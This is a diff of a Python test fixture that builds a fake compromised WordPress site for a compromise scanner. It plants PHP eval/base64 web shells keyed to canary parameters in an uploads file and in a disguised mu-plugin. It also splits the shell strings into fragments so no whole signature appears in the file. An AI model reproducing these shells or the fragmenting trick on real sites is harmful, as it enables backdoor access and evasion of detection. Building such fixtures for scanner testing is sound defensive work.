@@ -13,6 +13,8 @@ SINCE = "2026-09-01"
 KANARYA = ("CANARY_SHELL_KEY", "CANARY_MU_KEY", "CANARY_FAKE_PLUGIN_BODY", "CANARY_LOGIN", "CANARY_FIRST", "CANARY_CRON", "Q0FOQVJZX0I2NA", "owner@example.test", "$P$BCANARYHASH")
 HEADER = "<?php\n/* Plugin Name: {} */\n{}\n"
 SESSIZ = "<?php\n// Silence is golden.\n"
+# v2.16.1 Y3: sentetik shell metni PARCALI tutulur (dosyada birlesik dizgi YOK, yalniz kur() calisirken `kok` altinda birlesir); denetim: sabit_kapisi.py
+SHELL_PARCALARI = (("<?php ", "@ev", "al(ba", "se64_dec", "ode($_PO", "ST['CANARY_SHELL_KEY", "']));\n"), ("<?php\n", "@ev", "al(ba", "se64_dec", "ode($_REQ", "UEST['CANARY_MU_KEY", "']));\n"))
 
 
 def _yaz(kok, yol, icerik, zaman=ESKI):
@@ -65,9 +67,9 @@ def kur(kok, kirli):
         _yaz(site, y, v)
     if kirli:
         _yaz(site, "wp-includes/version.php", "<?php $wp_version = '9.9.9'; /* injected */\n")
-        _yaz(site, "wp-content/uploads/2026/09/x.php", "<?php @eval(base64_decode($_POST['CANARY_SHELL_KEY']));\n")
+        _yaz(site, "wp-content/uploads/2026/09/x.php", "".join(SHELL_PARCALARI[0]))
         _yaz(site, "wp-content/plugins/wp-cache-x/x.php", "<?php echo 'CANARY_FAKE_PLUGIN_BODY';\n")
-        _yaz(site, "wp-content/mu-plugins/object-cache-helper.php", "<?php\n@eval(base64_decode($_REQUEST['CANARY_MU_KEY']));\n")
+        _yaz(site, "wp-content/mu-plugins/object-cache-helper.php", "".join(SHELL_PARCALARI[1]))
         _yaz(site, "wp-content/themes/t/functions.php", "<?php\nadd_theme_support('title-tag');\n", YENI)
     for ad, icerik in (("checksums.txt", liste), ("dump.sql", _dump(kirli)), ("crontab.txt", _crontab(kirli))):
         (dis).mkdir(parents=True, exist_ok=True)
